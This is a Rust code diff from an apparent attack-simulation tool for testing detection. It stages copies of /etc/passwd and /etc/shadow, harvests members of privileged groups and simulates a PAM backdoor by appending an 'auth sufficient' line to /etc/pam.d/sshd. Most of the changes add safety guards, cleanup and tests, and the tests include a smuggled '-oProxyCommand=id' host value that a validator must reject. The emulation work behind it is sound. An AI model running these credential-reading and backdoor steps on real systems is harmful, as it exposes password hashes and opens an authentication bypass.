+            const DEFAULT_OUTPUT: &str = "/tmp/signalbench_passwd_shadow_report.json";
+            let requested_output = param(config, "output_file");
 
             let detailed_report = config
                 .parameters
@@ -4094,6 +4218,7 @@ impl AttackTechnique for EtcPasswdShadow {
             if dry_run {
                 info!("[DRY RUN] Would perform /etc/passwd and /etc/shadow enumeration:");
                 info!("[DRY RUN]   Running as root: {is_root}");
+                let output_file = requested_output.unwrap_or_else(|| DEFAULT_OUTPUT.to_string());
                 info!("[DRY RUN]   Output file: {output_file}");
                 info!("[DRY RUN]   Detailed report: {detailed_report}");
                 return Ok(SimulationResult {
@@ -4107,6 +4232,16 @@ impl AttackTechnique for EtcPasswdShadow {
                     cleanup_required: false,
                 });
             }
+
+            // The report and the staged copies of /etc/shadow: in a private
+            // directory, unless a path is named for the report
+            let mut run = RunFiles::new();
+            let stage_dir = run.dir(None, "/tmp/signalbench_passwd_shadow")?;
+            let output_file = run.claim(
+                requested_output
+                    .as_deref()
+                    .unwrap_or(&format!("{stage_dir}/signalbench_passwd_shadow_report.json")),
+            )?;
 
             info!("Starting user account enumeration (Session: {session_id})...");
             info!("Running as root: {is_root}");
@@ -4297,14 +4432,15 @@ impl AttackTechnique for EtcPasswdShadow {
             // preserves the existing /tmp/signalbench_* artefact prefix so the
             // cleanup path picks them up uniformly.
             let passwd_stage =
-                format!("/tmp/signalbench_passwd_stage_{session_id}.txt");
+                format!("{stage_dir}/signalbench_passwd_stage_{session_id}.txt");
             let shadow_stage =
-                format!("/tmp/signalbench_shadow_stage_{session_id}.txt");
+                format!("{stage_dir}/signalbench_shadow_stage_{session_id}.txt");
             let priv_stage =
-                format!("/tmp/signalbench_passwd_shadow_priv_{session_id}.txt");
-            let mut stage_artifacts: Vec<String> = Vec::new();
+                format!("{stage_dir}/signalbench_passwd_shadow_priv_{session_id}.txt");
 
-            let passwd_cmd = format!("cat /etc/passwd > {passwd_stage}");
+            // umask 077: the staged copies are 0600 (val110 PKC-06: the shadow
+            // copy was 0644 in /tmp, readable by any local user)
+            let passwd_cmd = format!("umask 077; cat /etc/passwd > {passwd_stage}");
             match Command::new("/bin/sh")
                 .arg("-c")
                 .arg(&passwd_cmd)
@@ -4313,7 +4449,6 @@ impl AttackTechnique for EtcPasswdShadow {
             {
                 Ok(out) if out.status.success() => {
                     info!("Phase 2b: Staged /etc/passwd to {passwd_stage}");
-                    stage_artifacts.push(passwd_stage.clone());
                 }
                 Ok(out) => warn!(
                     "Phase 2b: passwd stage exited {:?}",
@@ -4323,7 +4458,7 @@ impl AttackTechnique for EtcPasswdShadow {
             }
 
             if is_root {
-                let shadow_cmd = format!("cat /etc/shadow > {shadow_stage}");
+                let shadow_cmd = format!("umask 077; cat /etc/shadow > {shadow_stage}");
                 match Command::new("/bin/sh")
                     .arg("-c")
                     .arg(&shadow_cmd)
@@ -4332,7 +4467,6 @@ impl AttackTechnique for EtcPasswdShadow {
                 {
                     Ok(out) if out.status.success() => {
                         info!("Phase 2b: Staged /etc/shadow to {shadow_stage}");
-                        stage_artifacts.push(shadow_stage.clone());
                     }
                     Ok(out) => warn!(
                         "Phase 2b: shadow stage exited {:?}",
@@ -4345,7 +4479,7 @@ impl AttackTechnique for EtcPasswdShadow {
                 // chains grep with the shadow read and produces a focused
                 // privileged-account artefact the way a real attacker would.
                 let priv_cmd = format!(
-                    "grep -E '^(root|admin|sudo):' /etc/shadow > {priv_stage} 2>/dev/null || true"
+                    "umask 077; grep -E '^(root|admin|sudo):' /etc/shadow > {priv_stage} 2>/dev/null || true"
                 );
                 match Command::new("/bin/sh")
                     .arg("-c")
@@ -4358,12 +4492,61 @@ impl AttackTechnique for EtcPasswdShadow {
                             info!(
                                 "Phase 2b: Staged privileged shadow entries to {priv_stage}"
                             );
-                            stage_artifacts.push(priv_stage.clone());
                         }
                     }
                     Err(e) => warn!("Phase 2b: priv stage spawn failed: {e}"),
                 }
             }
+
+            // Phase 2c: /etc/group privileged-group enumeration, sudoers
+            // sanity check, and shadow-backup discovery - a full sweep
+            // beyond the per-user `groups` lookup above, matching real
+            // recon tooling (enum4linux-style privileged-group harvesting).
+            info!("Phase 2c: Enumerating /etc/group, checking sudoers, and shadow.bak...");
+
+            let mut privileged_group_members = serde_json::Map::new();
+            if let Ok(group_content) = fs::read_to_string("/etc/group") {
+                let privileged_group_names = ["sudo", "wheel", "admin", "docker", "root"];
+                for line in group_content.lines() {
+                    let fields: Vec<&str> = line.splitn(4, ':').collect();
+                    if fields.len() == 4 && privileged_group_names.contains(&fields[0]) {
+                        let members: Vec<&str> =
+                            fields[3].split(',').filter(|m| !m.is_empty()).collect();
+                        if !members.is_empty() {
+                            info!("  [GROUP] {}: {}", fields[0], members.join(", "));
+                            privileged_group_members
+                                .insert(fields[0].to_string(), serde_json::json!(members));
+                        }
+                    }
+                }
+            } else {
+                warn!("Failed to read /etc/group");
+            }
+            report["privileged_group_members"] =
+                serde_json::Value::Object(privileged_group_members);
+
+            let visudo_check = Command::new("visudo").args(["-c"]).output().await;
+            let sudoers_syntax_ok = match &visudo_check {
+                Ok(output) => {
+                    let stdout = String::from_utf8_lossy(&output.stdout);
+                    info!("visudo -c: {}", stdout.trim());
+                    output.status.success()
+                }
+                Err(e) => {
+                    warn!("visudo not available: {e}");
+                    false
+                }
+            };
+            report["sudoers_syntax_ok"] = serde_json::json!(sudoers_syntax_ok);
+
+            let shadow_backup_path = "/var/backups/shadow.bak";
+            let shadow_backup_readable = fs::read_to_string(shadow_backup_path).is_ok();
+            if shadow_backup_readable {
+                warn!("[CRITICAL] {shadow_backup_path} is readable!");
+            } else {
+                info!("{shadow_backup_path} not present or not readable");
+            }
+            report["shadow_backup_readable"] = serde_json::json!(shadow_backup_readable);
 
             // Phase 3: Generate comprehensive report
             info!("Phase 3: Generating user enumeration report...");
@@ -4384,13 +4567,9 @@ impl AttackTechnique for EtcPasswdShadow {
             let report_json = serde_json::to_string_pretty(&report)
                 .map_err(|e| format!("Failed to serialise report: {e}"))?;
 
-            fs::write(&output_file, report_json.as_bytes())
-                .map_err(|e| format!("Failed to write report file: {e}"))?;
+            run.write(&output_file, report_json.as_bytes())?;
 
             info!("User enumeration report saved to: {output_file}");
-
-            let mut all_artifacts = vec![output_file];
-            all_artifacts.extend(stage_artifacts);
 
             Ok(SimulationResult {
                 technique_id: self.info().id,
@@ -4403,7 +4582,7 @@ impl AttackTechnique for EtcPasswdShadow {
                     service_accounts.len(),
                     human_users.len()
                 ),
-                artifacts: all_artifacts,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -4413,15 +4592,7 @@ impl AttackTechnique for EtcPasswdShadow {
         Box::pin(async move {
             info!("Starting /etc/passwd and /etc/shadow enumeration cleanup...");
 
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed report file: {artifact}"),
-                        Err(e) => warn!("Failed to remove report file {artifact}: {e}"),
-                    }
-                }
-            }
-
+            remove_artifacts(artifacts)?;
             info!("/etc/passwd and /etc/shadow enumeration cleanup complete");
             Ok(())
         })
@@ -4450,6 +4621,157 @@ impl AttackTechnique for EtcPasswdShadow {
 //   - ldconfig invocation following the above writes
 //   - New "auth ... <path>.so" line in a PAM configuration file
 //
+/// Where T1556.003 keeps the module its sshd line names, the backup and the
+/// record of the run while /etc/pam.d is changed: a directory only root can
+/// make or fill, and one a reboot does not empty.  In /tmp, a run killed
+/// half way and a reboot later, any local user could have made the module
+/// the line names, and sshd would have loaded it as root.
+const PAM_STORE: &str = "/var/lib/signalbench_pam";
+/// The comment above every line T1556.003 adds.
+const PAM_MARKER: &str = "SIGNALBENCH-PAM-BACKDOOR";
+
+/// The PAM file T1556.003 may add its line to: this user's own regular file
+/// (never a link), one the destructive-write chokepoint does not protect,
+/// and in a directory nobody else can change.
+fn pam_target(path: &str) -> Result<std::path::PathBuf, String> {
+    use std::os::unix::fs::MetadataExt;
+    let real = crate::safety::workdir::resolve_parent(Path::new(path))?;
+    if crate::safety::destructive_write::is_protected_path(&real) {
+        return Err(format!("{} is protected", real.display()));
+    }
+    let meta = fs::symlink_metadata(&real).map_err(|e| format!("{}: {e}", real.display()))?;
+    if !meta.is_file() || meta.nlink() != 1 || meta.uid() != unsafe { libc::geteuid() } {
+        return Err(format!("{} is not a plain file of this user's", real.display()));
+    }
+    let text = fs::read_to_string(&real).map_err(|e| format!("{}: {e}", real.display()))?;
+    if text.contains(PAM_MARKER) {
+        return Err(format!(
+            "{} still holds the line of an earlier run: put it back first (docs/TECHNIQUES.md)",
+            real.display()
+        ));
+    }
+    trusted_file(&real)
+}
+
+/// The line one run adds, under its marker.
+fn pam_line(module: &str, session: &str) -> String {
+    format!("\n# {PAM_MARKER}-{session}\nauth sufficient {module}\n")
+}
+
+/// Append the line in one write; an error puts the file back as it was.
+fn add_pam_line(pam_file: &Path, backup: &Path, line: &str) -> Result<(), String> {
+    use std::os::unix::fs::OpenOptionsExt;
+    let written = fs::OpenOptions::new()
+        .append(true)
+        .custom_flags(libc::O_NOFOLLOW)
+        .open(pam_file)
+        .and_then(|mut f| f.write_all(line.as_bytes()));
+    written.map_err(|e| {
+        let e = format!("Failed to modify {}: {e}", pam_file.display());
+        match restore_pam(pam_file, backup) {
+            Ok(()) => e,
+            Err(left) => format!("{e}; {left}"),
+        }
+    })
+}
+
+/// Put the change on record, then make it.  Cleanup puts the file back from
+/// the record however far the run got: one that cannot be written means no
+/// change at all.
+fn add_recorded_pam_line(
+    run: &mut RunFiles,
+    record_file: &str,
+    record: &serde_json::Value,
+    target: &Path,
+    backup: &Path,
+    line: &str,
+) -> Result<(), String> {
+    run.write(record_file, record.to_string().as_bytes())?;
+    run.before_a_change();
+    if let Err(e) = add_pam_line(target, backup, line) {
+        // Put back already (the backup is used up): nothing for cleanup to
+        // restore.  Otherwise the record stays, and cleanup tries again.
+        if !backup.exists() {
+            let _ = fs::remove_file(record_file);
+        }
+        return Err(e);
+    }
+    Ok(())
+}
+
+/// Put the PAM file back from `backup` in one rename, and check that no line
+/// of ours is left.  On an error the backup stays.
+fn restore_pam(pam_file: &Path, backup: &Path) -> Result<(), String> {
+    crate::safety::restore_file_backup(backup, pam_file).map_err(|e| {
+        format!("{} not restored from {}: {e}", pam_file.display(), backup.display())
+    })?;
+    match fs::read_to_string(pam_file) {
+        Ok(text) if !text.contains(PAM_MARKER) => Ok(()),
+        Ok(_) => Err(format!("{} still holds a SignalBench line", pam_file.display())),
+        Err(e) => Err(format!("{} not checked after its restore: {e}", pam_file.display())),
+    }
+}
+
+/// T1556.003's cleanup from its record: the PAM file first, then what cp
+/// put in a module directory, then the run's own files.  When the PAM file
+/// could not be put back, the record, the backup and the module stay and
+/// the cleanup is an Err (rc safety S15: it deleted the only backup and
+/// said Ok).
+fn pam_cleanup(artifacts: &[String]) -> Result<(), String> {
+    let records: Vec<&String> = artifacts
+        .iter()
+        .filter(|a| a.contains("_pam_backdoor_") && a.ends_with(".json"))
+        .collect();
+    let record = records
+        .iter()
+        .find(|r| Path::new(r).exists())
+        .or(records.first());
+    let mut problems = Vec::new();
+    if let Some(record) = record {
+        let json: serde_json::Value = fs::read_to_string(record)
+            .map_err(|e| e.to_string())
+            .and_then(|c| serde_json::from_str(&c).map_err(|e| e.to_string()))
+            .map_err(|e| {
+                format!("cannot read {record}: {e}; nothing removed -- check /etc/pam.d for a SIGNALBENCH line")
+            })?;
+        if json["pam_modified"].as_bool().unwrap_or(false) {
+            let pam_file = json["pam_file"].as_str().unwrap_or_default();
+            let backup = json["backup_file"].as_str().unwrap_or_default();
+            restore_pam(Path::new(pam_file), Path::new(backup))
+                .map_err(|e| format!("{e}; the backup and {record} are kept"))?;
+            info!("[OK] Restored {pam_file} from backup ({backup})");
+        }
+        // Copies cp made -- but ONLY where the destination is not under a
+        // protected path.  Cleanup must never delete a file it didn't
+        // create; execute()'s guard means a "successful" entry is always a
+        // path the pre-flight allowed, and it is checked again here against
+        // a tampered record or a guard loosened later.
+        for copy in json["copy_attempts"].as_array().into_iter().flatten() {
+            if !copy["success"].as_bool().unwrap_or(false) {
+                continue;
+            }
+            let Some(dest) = copy["dest"].as_str() else {
+                continue;
+            };
+            match crate::utils::remove_artifact(dest) {
+                Ok(_) => info!("[OK] Removed system-dir copy: {dest}"),
+                Err(e) => {
+                    warn!("[REFUSED] Cleanup will NOT remove {dest}: {e}");
+                    problems.push(e);
+                }
+            }
+        }
+    }
+    if let Err(e) = remove_artifacts(artifacts) {
+        problems.push(e);
+    }
+    if problems.is_empty() {
+        Ok(())
+    } else {
+        Err(problems.join("; "))
+    }
+}
+
 pub struct PamBackdoor {}
 
 #[async_trait]
@@ -4460,12 +4782,15 @@ impl AttackTechnique for PamBackdoor {
             name: "PAM Backdoor".to_string(),
             description: "Simulates the post-XZ Utils (CVE-2024-3094) PAM backdoor \
                           TTP: writes a fake signalbench-prefixed PAM module ELF \
-                          file to /tmp, attempts (in a safety-guarded way) to copy \
+                          file to a private directory in /tmp, attempts (in a safety-guarded way) to copy \
                           it into every standard PAM module directory \
                           (/lib/security/, /lib/x86_64-linux-gnu/security/, \
                           /lib64/security/, /usr/lib/security/), and (when running \
                           as root) backs up /etc/pam.d/sshd before appending an \
-                          \"auth sufficient <fake.so>\" backdoor line.  Finally \
+                          \"auth sufficient <fake.so>\" backdoor line -- naming a \
+                          copy of the fake module under /var/lib, which only \
+                          root can create, so nobody else can ever supply the \
+                          module, not even after a reboot.  Finally \
                           invokes ldconfig to flush the dynamic linker cache.  \
                           Safety rails: the technique will REFUSE to use any real \
                           PAM module name (pam_unix.so etc) and will REFUSE to \
@@ -4510,6 +4835,7 @@ impl AttackTechnique for PamBackdoor {
             platforms: vec!["Linux".to_string()],
             permissions: vec![],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -4568,19 +4894,14 @@ impl AttackTechnique for PamBackdoor {
                 ));
             }
 
-            let fake_so = format!("/tmp/signalbench_pam_{session_id}.so");
-            let backup_file = format!("/tmp/signalbench_pam_backup_{session_id}.bak");
-            let artifacts_file = format!("/tmp/signalbench_pam_backdoor_{session_id}.json");
             let is_root = unsafe { libc::geteuid() } == 0;
-
-            let mut artifacts: Vec<String> = vec![artifacts_file.clone()];
 
             if dry_run {
                 info!("[DRY RUN] Would deploy PAM backdoor:");
-                info!("[DRY RUN]   Fake module:       {fake_so}");
+                info!("[DRY RUN]   Fake module:       /tmp/signalbench_pam_<random>/signalbench_pam_{session_id}.so");
                 info!("[DRY RUN]   Module filename:   {module_name}");
                 info!("[DRY RUN]   Target PAM config: {pam_file}");
-                info!("[DRY RUN]   Backup path:       {backup_file}");
+                info!("[DRY RUN]   Backup and module: {PAM_STORE}_<random>/");
                 info!("[DRY RUN]   Running as root:   {is_root}");
                 return Ok(SimulationResult {
                     technique_id: self.info().id,
@@ -4592,6 +4913,10 @@ impl AttackTechnique for PamBackdoor {
                     cleanup_required: false,
                 });
             }
+
+            let mut run = RunFiles::new();
+            let work_dir = run.dir(None, "/tmp/signalbench_pam")?;
+            let fake_so = format!("{work_dir}/signalbench_pam_{session_id}.so");
 
             info!("Starting PAM backdoor simulation (Session: {session_id})...");
             info!("Target PAM config: {pam_file}");
@@ -4624,15 +4949,9 @@ impl AttackTechnique for PamBackdoor {
             blob.extend_from_slice(b"pam_get_authtok\x00pam_get_user\x00");
             blob.extend_from_slice(b"libc.so.6\x00libpam.so.0\x00");
 
-            match fs::write(&fake_so, &blob) {
-                Ok(_) => {
-                    info!("[OK] Fake PAM module written ({} bytes)", blob.len());
-                    artifacts.push(fake_so.clone());
-                }
-                Err(e) => {
-                    return Err(format!("Failed to write fake .so to /tmp: {e}"));
-                }
-            }
+            run.write(&fake_so, &blob)
+                .map_err(|e| format!("Failed to write fake .so to /tmp: {e}"))?;
+            info!("[OK] Fake PAM module written ({} bytes)", blob.len());
 
             // -- Phase 2: attempt copies into PAM module directories ----------
             // Each candidate destination is run through guarded_can_write
@@ -4656,6 +4975,7 @@ impl AttackTechnique for PamBackdoor {
                 "/usr/lib/security/",
             ];
             let mut copy_attempts: Vec<(String, bool)> = Vec::new();
+            let mut refused_copies = 0usize;
             for dir in pam_target_dirs {
                 let dest = format!("{dir}{module_name}");
                 let dest_path = std::path::Path::new(&dest);
@@ -4668,6 +4988,7 @@ impl AttackTechnique for PamBackdoor {
                         "  [REFUSED] cp {fake_so} -> {dest}: {reason}"
                     );
                     copy_attempts.push((dest, false));
+                    refused_copies += 1;
                     continue;
                 }
 
@@ -4680,7 +5001,6 @@ impl AttackTechnique for PamBackdoor {
                              safety gate (was not protected and did not pre-exist); \
                              the fake .so will be cleaned up"
                         );
-                        artifacts.push(dest.clone());
                         copy_attempts.push((dest, true));
                     }
                     Ok(o) => {
@@ -4701,38 +5021,64 @@ impl AttackTechnique for PamBackdoor {
             // -- Phase 3: backup + modify /etc/pam.d/sshd (root only) ---------
             // Even without root, attempt to READ the file so the open()
             // syscall is captured -- a probe is still telemetry.
-            let force_mode = config.force;
-            let pam_modified = if (is_root || force_mode) && Path::new(&pam_file).exists() {
-                if !is_root && force_mode {
-                    warn!("Phase 3: Not root but force mode active -- attempting PAM write (expect EACCES)");
-                }
+            //
+            // The record of what will be changed is on disk before it is:
+            // cleanup puts the file back from it however far this got, and a
+            // record that cannot be written means no change at all.
+            let copy_meta: Vec<serde_json::Value> = copy_attempts
+                .iter()
+                .map(|(dest, ok)| serde_json::json!({"dest": dest, "success": ok}))
+                .collect();
+            let record = serde_json::json!({
+                "session_id":     session_id,
+                "fake_so":        fake_so,
+                "pam_file":       pam_file,
+                "module_name":    module_name,
+                "pam_modified":   false,
+                "backup_file":    null,
+                "copy_attempts":  copy_meta,
+                "is_root":        is_root,
+                "timestamp":      chrono::Local::now().to_rfc3339(),
+            });
+            let mut pam_modified = false;
+            let mut pam_note = "read-only probed (no root or file missing)".to_string();
+            if is_root && Path::new(&pam_file).exists() {
                 info!("Phase 3: Backing up and modifying {pam_file}");
-                match fs::copy(&pam_file, &backup_file) {
-                    Ok(_) => {
-                        info!("[OK] Backup created: {backup_file}");
-                        artifacts.push(backup_file.clone());
-                        let mut content =
-                            fs::read_to_string(&pam_file).unwrap_or_default();
-                        let backdoor_line = format!(
-                            "\n# SIGNALBENCH-PAM-BACKDOOR-{session_id}\n\
-                             auth sufficient {fake_so}\n"
-                        );
-                        content.push_str(&backdoor_line);
-                        match fs::write(&pam_file, content) {
-                            Ok(_) => {
-                                info!("[OK] Appended backdoor line to {pam_file}");
-                                true
-                            }
-                            Err(e) => {
-                                warn!("Failed to modify {pam_file}: {e}");
-                                false
-                            }
-                        }
+                let changed = (|| -> Result<(), String> {
+                    let target = pam_target(&pam_file)?;
+                    let store = run.dir(None, PAM_STORE)?;
+                    let module = format!("{store}/signalbench_pam_{session_id}.so");
+                    run.write(&module, &blob)?;
+                    let backup = format!("{store}/signalbench_pam_backup_{session_id}.bak");
+                    drop(run.create(&backup)?);
+                    crate::safety::copy_backup_preserving_times(&target, Path::new(&backup))
+                        .map_err(|e| format!("Failed to backup {pam_file}: {e}"))?;
+                    info!("[OK] Backup created: {backup}");
+                    let mut changed = record.clone();
+                    changed["pam_modified"] = serde_json::json!(true);
+                    changed["pam_file"] = serde_json::json!(target.to_string_lossy());
+                    changed["backup_file"] = serde_json::json!(backup);
+                    let record_file = format!("{store}/signalbench_pam_backdoor_{session_id}.json");
+                    let line = pam_line(&module, &session_id);
+                    add_recorded_pam_line(&mut run, &record_file, &changed, &target, Path::new(&backup), &line)?;
+                    info!("[OK] Appended backdoor line to {pam_file} (module {module})");
+                    Ok(())
+                })();
+                match changed {
+                    Ok(()) => {
+                        pam_modified = true;
+                        pam_note = "modified with backup".to_string();
                     }
                     Err(e) => {
-                        warn!("Failed to backup {pam_file}: {e}");
-                        false
+                        warn!("{pam_file} left as it was: {e}");
+                        pam_note = format!("left as it was ({e})");
                     }
+                }
+            } else if config.force && !is_root && Path::new(&pam_file).exists() {
+                warn!("Phase 3: Not root but force mode active -- attempting PAM write (expect EACCES)");
+                // opened for writing, nothing written
+                if let Err(e) = fs::OpenOptions::new().append(true).open(&pam_file) {
+                    info!("Failed to modify {pam_file}: {e}");
                 }
             } else {
                 if !is_root {
@@ -4742,15 +5088,24 @@ impl AttackTechnique for PamBackdoor {
                 }
                 // A failed open() of /etc/pam.d/sshd is still a detection signal.
                 let _ = fs::read_to_string(&pam_file);
-                false
-            };
+            }
+            if !pam_modified {
+                let _ = run.write(
+                    &format!("{work_dir}/signalbench_pam_backdoor_{session_id}.json"),
+                    record.to_string().as_bytes(),
+                );
+            }
+
+            // The files are the cleanup's from here on: the backup is not
+            // removed before the PAM file is back.
+            let artifacts = run.finish();
 
             // -- Phase 4: ldconfig invocation ---------------------------------
             // Real attackers run ldconfig after dropping a new .so so the
             // dynamic linker cache picks it up.  Even when our cp calls
             // failed, ldconfig is the canonical follow-on signal.
             info!("Phase 4: Invoking ldconfig");
-            let ldconfig_result = Command::new("ldconfig").output().await;
+            let ldconfig_result = Command::whole("ldconfig").output().await;
             match ldconfig_result {
                 Ok(o) if o.status.success() => {
                     info!("[OK] ldconfig executed");
@@ -4767,42 +5122,14 @@ impl AttackTechnique for PamBackdoor {
                 }
             }
 
-            // -- Persist artifact metadata for cleanup -----------------------
-            let copy_meta: Vec<serde_json::Value> = copy_attempts
-                .iter()
-                .map(|(dest, ok)| serde_json::json!({"dest": dest, "success": ok}))
-                .collect();
-            let metadata = serde_json::json!({
-                "session_id":     session_id,
-                "fake_so":        fake_so,
-                "pam_file":       pam_file,
-                "module_name":    module_name,
-                "pam_modified":   pam_modified,
-                "backup_file":    if pam_modified { Some(backup_file.clone()) } else { None },
-                "copy_attempts":  copy_meta,
-                "is_root":        is_root,
-                "timestamp":      chrono::Local::now().to_rfc3339(),
-            });
-            if let Err(e) = fs::write(&artifacts_file, metadata.to_string()) {
-                warn!("Failed to write artifact metadata {artifacts_file}: {e}");
-            }
-
-            let successful_copies =
-                copy_attempts.iter().filter(|(_, ok)| *ok).count();
             Ok(SimulationResult {
                 technique_id: self.info().id,
                 success: true,
                 message: format!(
-                    "PAM backdoor simulated: fake module at {fake_so}, {} cp attempts \
-                     ({} succeeded), {} {} (ldconfig invoked).",
-                    copy_attempts.len(),
-                    successful_copies,
+                    "PAM backdoor simulated: fake module at {fake_so}, {}, {} {} (ldconfig invoked).",
+                    pam_copy_summary(&copy_attempts, refused_copies),
                     pam_file,
-                    if pam_modified {
-                        "modified with backup"
-                    } else {
-                        "read-only probed (no root or file missing)"
-                    },
+                    pam_note,
                 ),
                 artifacts,
                 cleanup_required: true,
@@ -4814,112 +5141,274 @@ impl AttackTechnique for PamBackdoor {
         Box::pin(async move {
             info!("Cleaning up PAM backdoor artifacts...");
 
-            // Read metadata file to discover backup path and successful copies.
-            let meta_file = artifacts
-                .iter()
-                .find(|a| a.contains("_pam_backdoor_") && a.ends_with(".json"));
-            if let Some(meta_path) = meta_file {
-                if let Ok(content) = fs::read_to_string(meta_path) {
-                    if let Ok(json) =
-                        serde_json::from_str::<serde_json::Value>(&content)
-                    {
-                        // Restore PAM config from backup if it was modified.
-                        if json["pam_modified"].as_bool().unwrap_or(false) {
-                            let backup = json["backup_file"].as_str().unwrap_or("");
-                            let pam_file = json["pam_file"].as_str().unwrap_or("");
-                            if !backup.is_empty()
-                                && !pam_file.is_empty()
-                                && Path::new(backup).exists()
-                            {
-                                match fs::copy(backup, pam_file) {
-                                    Ok(_) => info!(
-                                        "[OK] Restored {pam_file} from backup ({backup})"
-                                    ),
-                                    Err(e) => warn!(
-                                        "Failed to restore {pam_file} from backup: {e}"
-                                    ),
-                                }
-                            }
-                        }
-
-                        // Remove successful copies in system PAM directories
-                        // -- but ONLY if the destination is not under a
-                        // protected path.  Cleanup must never delete a file
-                        // it didn't create.  The execute() phase 2 guard
-                        // means a "successful" entry here should always be
-                        // a path that pre-flight allowed (i.e., not
-                        // protected), but we re-check at cleanup time to
-                        // defend against a tampered metadata file or a
-                        // future code change in execute() that loosens the
-                        // guard.
-                        if let Some(copies) = json["copy_attempts"].as_array() {
-                            for c in copies {
-                                if !c["success"].as_bool().unwrap_or(false) {
-                                    continue;
-                                }
-                                let Some(dest) = c["dest"].as_str() else {
-                                    continue;
-                                };
-                                let dest_path = Path::new(dest);
-                                if let Err(reason) =
-                                    crate::safety::destructive_write::guarded_can_remove(
-                                        dest_path,
-                                    )
-                                {
-                                    warn!(
-                                        "[REFUSED] Cleanup will NOT remove {dest}: \
-                                         {reason}.  This path is structurally \
-                                         protected -- a successful cp recorded \
-                                         against it suggests metadata tampering \
-                                         or a guard regression; leaving the file \
-                                         in place is the safe action."
-                                    );
-                                    continue;
-                                }
-                                if dest_path.exists() {
-                                    match fs::remove_file(dest_path) {
-                                        Ok(_) => info!(
-                                            "[OK] Removed system-dir copy: {dest}"
-                                        ),
-                                        Err(e) => warn!(
-                                            "Failed to remove {dest}: {e}"
-                                        ),
-                                    }
-                                }
-                            }
-                        }
-                    }
-                }
-            }
-
-            // Remove all artifact files (fake .so, backup, metadata).  Same
-            // guard applies: an artifact path under a protected dir is a
-            // smell, refuse to remove it.
-            for artifact in artifacts {
-                let artifact_path = Path::new(artifact);
-                if !artifact_path.exists() {
-                    continue;
-                }
-                if let Err(reason) =
-                    crate::safety::destructive_write::guarded_can_remove(artifact_path)
-                {
-                    warn!(
-                        "[REFUSED] Cleanup will NOT remove artifact {artifact}: \
-                         {reason}.  Path is structurally protected; leaving in \
-                         place rather than risk deleting a real system file."
-                    );
-                    continue;
-                }
-                match fs::remove_file(artifact_path) {
-                    Ok(_) => info!("[OK] Removed artifact: {artifact}"),
-                    Err(e) => {
-                        warn!("Failed to remove artifact {artifact}: {e}")
-                    }
-                }
-            }
-
+            pam_cleanup(artifacts)?;
             info!("PAM backdoor cleanup complete");
             Ok(())
         })
+    }
+}
+
+#[cfg(test)]
+mod val110_tests {
+    use super::*;
+
+    /// rc3 HYDRA-1: what hydra leaves in its directory goes with the run's.
+    #[tokio::test]
+    async fn hydra_leaves_nothing_where_signalbench_was_started() {
+        let t = tempfile::tempdir().unwrap();
+        let out = run_hydra("pwd; echo passwords > ./hydra.restore", t.path().to_str().unwrap()).await.unwrap();
+        assert_eq!(String::from_utf8_lossy(&out.stdout).trim(), fs::canonicalize(t.path()).unwrap().to_str().unwrap());
+        assert!(t.path().join("hydra.restore").exists());
+    }
+
+    #[test]
+    fn a_target_host_is_a_name_or_an_address() {
+        for host in ["localhost", "db-1.corp.example", "192.0.2.7", "2001:db8::7", "fe80::1%eth0"] {
+            assert_eq!(plain_host(host), Ok(()), "{host}");
+        }
+        for host in ["", "-oProxyCommand=id", "192.0.2.7:22", "a b", "h/x", "user@h"] {
+            assert!(plain_host(host).is_err(), "{host}");
+        }
+    }
+
+    /// val110 PKC-18
+    #[test]
+    fn auth_log_entries_are_not_claimed_without_an_ssh_server() {
+        let m = brute_force_message("localhost", "22", 8, 8, 0, false, 0);
+        assert!(m.starts_with("[UNAVAILABLE]") && !m.contains("auth.log entries generated"), "{m}");
+        let m = brute_force_message("localhost", "22", 8, 8, 0, true, 6);
+        assert!(m.contains("6 reached the server's password check"), "{m}");
+        assert!(ssh_attempt_reached_auth(Some(5), ""));
+        assert!(ssh_attempt_reached_auth(Some(255), "root@localhost: Permission denied (publickey,password)."));
+        assert!(!ssh_attempt_reached_auth(Some(255), "ssh: connect to host localhost port 22: Connection refused"));
+    }
+
+    /// val110 PKC-19: four refusals were reported as "4 cp attempts".
+    #[test]
+    fn refused_pam_copies_are_not_called_cp_attempts() {
+        let attempts: Vec<(String, bool)> = (0..4).map(|i| (format!("/lib/{i}"), false)).collect();
+        assert_eq!(
+            pam_copy_summary(&attempts, 4),
+            "0 cp executed (0 succeeded), 4 refused by the safety gate"
+        );
+    }
+
+    fn mode(p: &Path) -> u32 {
+        use std::os::unix::fs::PermissionsExt;
+        fs::symlink_metadata(p).unwrap().permissions().mode() & 0o777
+    }
+
+    const SSHD: &str = "@include common-auth\naccount required pam_nologin.so\n";
+
+    /// rc safety S15: a PAM file that could not be put back was a warning, and
+    /// its only backup deleted.  It is put back whole, or cleanup is an Err
+    /// and the backup, the record and the module stay.
+    #[test]
+    fn a_pam_file_not_put_back_is_an_error_and_its_backup_stays() {
+        use std::os::unix::fs::PermissionsExt;
+        let d = tempfile::tempdir().unwrap();
+        let etc = d.path().join("pam.d");
+        fs::create_dir(&etc).unwrap();
+        let sshd = etc.join("sshd");
+        fs::write(&sshd, SSHD).unwrap();
+        fs::set_permissions(&sshd, fs::Permissions::from_mode(0o644)).unwrap();
+        let store = d.path().join("store");
+        fs::create_dir(&store).unwrap();
+        let backup = store.join("signalbench_pam_backup_s.bak");
+        let record = store.join("signalbench_pam_backdoor_s.json");
+        let module = store.join("signalbench_pam_s.so");
+        let artifacts = vec![record.display().to_string(), store.display().to_string()];
+        let prepare = || {
+            fs::create_dir_all(&store).unwrap();
+            let target = pam_target(sshd.to_str().unwrap()).unwrap();
+            crate::safety::copy_backup_preserving_times(&target, &backup).unwrap();
+            fs::write(&module, "elf").unwrap();
+            fs::write(
+                &record,
+                serde_json::json!({"pam_modified": true, "pam_file": sshd, "backup_file": backup, "copy_attempts": []})
+                    .to_string(),
+            )
+            .unwrap();
+            add_pam_line(&target, &backup, &pam_line(module.to_str().unwrap(), "s")).unwrap();
+        };
+        prepare();
+        let text = fs::read_to_string(&sshd).unwrap();
+        assert!(text.starts_with(SSHD) && text.contains(&format!("auth sufficient {}", module.display())), "{text}");
+        pam_cleanup(&artifacts).unwrap();
+        assert_eq!(fs::read_to_string(&sshd).unwrap(), SSHD);
+        assert_eq!(mode(&sshd), 0o644, "sshd reads it");
